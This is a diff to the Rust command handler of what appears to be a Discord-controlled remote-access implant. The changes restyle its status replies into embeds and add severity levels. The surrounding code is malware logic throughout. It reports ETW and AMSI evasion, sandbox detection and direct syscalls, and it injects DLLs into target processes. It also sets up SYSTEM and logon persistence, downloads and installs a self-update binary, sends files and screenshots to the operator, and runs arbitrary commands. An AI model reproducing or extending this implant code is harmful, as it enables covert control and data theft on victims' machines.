@@ -6,7 +6,9 @@ use crate::net;
 use crate::os;
 
 use super::run::{restart, Ctx};
-use super::util::{is_elevated, is_hex64, pe_is_dll, sandbox_score, uptime, valid_pe};
+use super::util::{
+    hhmm, host_name, is_elevated, is_hex64, pe_is_dll, sandbox_score, uptime, valid_pe,
+};
 use super::VERSION;
 
 pub fn handle(ctx: &Ctx, cmd: &str, files: &[String], msg_id: &str) -> cmd::Out {
@@ -18,46 +20,84 @@ pub fn handle(ctx: &Ctx, cmd: &str, files: &[String], msg_id: &str) -> cmd::Out 
     };
     match name {
         "status" => {
+            use crate::net::discord::esc;
             let s = ctx.st.lock().unwrap();
-            out.text = format!(
-                "pid {} · up {}s · v{}\nauth {} · persist {} · allow `{}`\nchan `{}` ({})\nelev {} · sandbox {} · mode {} · etw {} · amsi {} · sc {}",
-                std::process::id(),
-                uptime(),
-                VERSION,
-                s.get("auth").unwrap_or_else(|| {
-                    let a = ctx.client.auth_status();
-                    if a == 0 {
-                        "0".into()
-                    } else {
-                        a.to_string()
-                    }
-                }),
-                s.get("persist").unwrap_or_else(|| "?".into()),
-                s.get("allow").unwrap_or_else(|| "all".into()),
-                s.get("chan").unwrap_or_default(),
-                s.get("chan_how").unwrap_or_default(),
-                u8::from(is_elevated()),
-                sandbox_score(),
-                if os::persist::is_dll() { "dll" } else { "exe" },
-                u8::from(os::evasion::report().0),
-                u8::from(os::evasion::report().1),
-                u8::from(os::syscalls::direct())
-            );
+            let auth = s.get("auth").unwrap_or_else(|| {
+                let a = ctx.client.auth_status();
+                if a == 0 {
+                    "0".into()
+                } else {
+                    a.to_string()
+                }
+            });
+            let persist = s.get("persist").unwrap_or_else(|| "?".into());
+            let chan = s.get("chan").unwrap_or_default();
+            let how = s.get("chan_how").unwrap_or_default();
+            let allow = s.get("allow").unwrap_or_else(|| "all".into());
+            let mode = if os::persist::is_dll() { "dll" } else { "exe" };
+            let elev = u8::from(is_elevated());
+            let sandbox = sandbox_score();
+            let (etw, amsi) = os::evasion::report();
+            let sc = os::syscalls::direct();
+            let color = if s.get("token_err").is_some() || s.get("guild_err").is_some() {
+                0xE74C3C
+            } else if auth != "0" || persist != "ok" {
+                0xE67E22
+            } else {
+                0x2ECC71
+            };
+            let mut desc = String::new();
             if let Some(c) = s.get("crash") {
-                out.text.push_str(&format!("\ncrash `{c}`"));
+                desc.push_str(&format!("crash `{c}`\n"));
             }
             if s.get("guild_err").is_some() {
-                out.text.push_str("\nguild: invalid");
+                desc.push_str("guild: invalid\n");
             }
             if s.get("token_err").is_some() {
-                out.text.push_str("\ntoken: placeholder");
+                desc.push_str("token: placeholder\n");
+            }
+            let d = if desc.is_empty() {
+                String::new()
+            } else {
+                format!("\"description\":{},", esc(desc.trim_end()))
+            };
+            let f = |name: &str, value: String, inline: bool| {
+                format!(
+                    "{{\"name\":\"{name}\",\"value\":{},\"inline\":{inline}}}",
+                    esc(&value)
+                )
+            };
+            let fields = vec![
+                f("PID", std::process::id().to_string(), true),
+                f("Uptime", format!("{}s", uptime()), true),
+                f("Version", VERSION.into(), true),
+                f("Auth", auth, true),
+                f("Persistence", persist, true),
+                f("Mode", mode.into(), true),
+                f("Channel", format!("`{chan}` ({how})"), false),
+                f("Allowlist", format!("`{allow}`"), false),
+                f("Elevation", elev.to_string(), true),
+                f("Sandbox", sandbox.to_string(), true),
+                f("Syscalls", u8::from(sc).to_string(), true),
+                f("ETW", u8::from(etw).to_string(), true),
+                f("AMSI", u8::from(amsi).to_string(), true),
+            ]
+            .join(",");
+            out.text.clear();
+            out.embed = Some(format!(
+                "{{\"title\":\"Status\",\"color\":{color},{d}\
+                 \"fields\":[{fields}],\"footer\":{{\"text\":{}}}}}",
+                esc(&format!("{} · v{} · {}", host_name(), VERSION, hhmm()))
+            ));
+            if color != 0x2ECC71 {
+                out.level = cmd::Level::Warning;
             }
         }
         "ls" | "id" => {
             let s = ctx.st.lock().unwrap();
-            // the reply prefix is the host already; keep the row to the facts
+            // the reply prefix is the host already; the row is secondary info
             out.text = format!(
-                "node {} · {} · mode {}",
+                "-# node `{}` · {} · mode {}",
                 s.get("node").unwrap_or_default(),
                 if is_elevated() { "elev" } else { "user" },
                 if os::persist::is_dll() { "dll" } else { "exe" }
@@ -142,9 +182,16 @@ pub fn handle(ctx: &Ctx, cmd: &str, files: &[String], msg_id: &str) -> cmd::Out 
                             .map(|n| n.to_string_lossy().into_owned())
                             .unwrap_or_else(|| "file.bin".into());
                         out.files.push((name, b));
+                        out.level = cmd::Level::Success;
                     }
-                    Ok(b) => out.text = format!("too large ({} B, cap 8 MiB)", b.len()),
-                    Err(e) => out.text = format!("{e}"),
+                    Ok(b) => {
+                        out.level = cmd::Level::Warning;
+                        out.text = format!("too large ({} B, cap 8 MiB)", b.len());
+                    }
+                    Err(e) => {
+                        out.level = cmd::Level::Error;
+                        out.text = format!("{e}");
+                    }
                 }
             }
         }
@@ -173,15 +220,24 @@ pub fn handle(ctx: &Ctx, cmd: &str, files: &[String], msg_id: &str) -> cmd::Out 
             };
             out.text = match (pid, dll) {
                 (Some(p), Some(d)) => match os::inject::inject(p, std::path::Path::new(d)) {
-                    Ok(base) => format!("loaded at {base:#x}"),
-                    Err(e) => format!("inject: {e}"),
+                    Ok(base) => {
+                        out.level = cmd::Level::Success;
+                        format!("loaded at {base:#x}")
+                    }
+                    Err(e) => {
+                        out.level = cmd::Level::Error;
+                        format!("inject: {e}")
+                    }
                 },
                 _ => "usage: !inject <pid> <dll path>".into(),
             };
         }
         "mods" => {
             out.text = match arg.trim().parse::<u32>() {
-                Ok(p) => os::inject::modules(p),
+                Ok(p) => {
+                    out.level = cmd::Level::Info;
+                    os::inject::modules(p)
+                }
                 Err(_) => "usage: !mods <pid>".into(),
             };
         }
@@ -194,14 +250,25 @@ pub fn handle(ctx: &Ctx, cmd: &str, files: &[String], msg_id: &str) -> cmd::Out 
                 }
             }
             "system" if !is_elevated() => {
+                out.level = cmd::Level::Warning;
                 out.text = "watchdog system needs an elevated agent".into()
             }
             "system" => {
                 let ok = os::persist::watchdog("system", true);
+                out.level = if ok {
+                    cmd::Level::Success
+                } else {
+                    cmd::Level::Error
+                };
                 out.text = format!("watchdog system {}", if ok { "ok" } else { "failed" });
             }
             "on" | "off" => {
                 let ok = os::persist::watchdog("logon", arg == "on");
+                out.level = if ok {
+                    cmd::Level::Success
+                } else {
+                    cmd::Level::Error
+                };
                 out.text = format!("watchdog {arg} {}", if ok { "ok" } else { "failed" });
             }
             _ => out.text = "usage: !watchdog [on|system|off]".into(),
@@ -342,6 +409,7 @@ pub fn handle(ctx: &Ctx, cmd: &str, files: &[String], msg_id: &str) -> cmd::Out 
             let t = os::persist::target();
             let old = t.with_extension("old");
             if !old.exists() {
+                out.level = cmd::Level::Warning;
                 out.text = "no rollback image".into();
             } else {
                 let bak = t.with_extension("bak");
@@ -354,8 +422,10 @@ pub fn handle(ctx: &Ctx, cmd: &str, files: &[String], msg_id: &str) -> cmd::Out 
                     drop(s);
                     let c = ctx.chan.lock().unwrap().clone();
                     let _ = ctx.client.send_text(&c, "rolled back, restarting");
+                    out.level = cmd::Level::Warning;
                     restart(&["--wait", "--now"]);
                 }
+                out.level = cmd::Level::Error;
                 out.text = "rollback failed".into();
             }
         }
@@ -365,13 +435,16 @@ pub fn handle(ctx: &Ctx, cmd: &str, files: &[String], msg_id: &str) -> cmd::Out 
             let want = parts.next().unwrap_or("");
             let url = files.first().map(|s| s.as_str()).unwrap_or(url);
             if !url.starts_with("https://") {
+                out.level = cmd::Level::Error;
                 out.text = "update: https URL required".into();
             } else if !is_hex64(want) {
+                out.level = cmd::Level::Error;
                 out.text = "update: usage: !update <https url|attachment> <hmac>".into();
             } else {
                 match ctx.client.download(url, 40 * 1024 * 1024) {
                     Some(b) if b.len() > 64 * 1024 => {
                         if !valid_pe(&b) {
+                            out.level = cmd::Level::Error;
                             out.text = "update: not a PE32+ x64 image".into();
                         } else if pe_is_dll(&b) != os::persist::is_dll() {
                             out.text = format!(
@@ -380,13 +453,21 @@ pub fn handle(ctx: &Ctx, cmd: &str, files: &[String], msg_id: &str) -> cmd::Out 
                                 if pe_is_dll(&b) { "dll" } else { "exe" }
                             );
                         } else if !cmd::verify_hmac(&b, want) {
+                            out.level = cmd::Level::Error;
                             out.text = "update: HMAC mismatch".into();
                         } else {
                             out = do_update(ctx, b);
+                            out.level = cmd::Level::Processing;
                         }
                     }
-                    Some(b) => out.text = format!("update: too small ({} B)", b.len()),
-                    None => out.text = "update: download failed".into(),
+                    Some(b) => {
+                        out.level = cmd::Level::Error;
+                        out.text = format!("update: too small ({} B)", b.len());
+                    }
+                    None => {
+                        out.level = cmd::Level::Error;
+                        out.text = "update: download failed".into();
+                    }
                 }
             }
         }
@@ -403,6 +484,9 @@ pub fn handle(ctx: &Ctx, cmd: &str, files: &[String], msg_id: &str) -> cmd::Out 
         }
         "screenshot" => out = cmd::screenshot_file(),
         _ => out = cmd::run(rest),
+    }
+    if out.text.starts_with("usage:") && out.level == cmd::Level::Info {
+        out.level = cmd::Level::Error;
     }
     out
 }
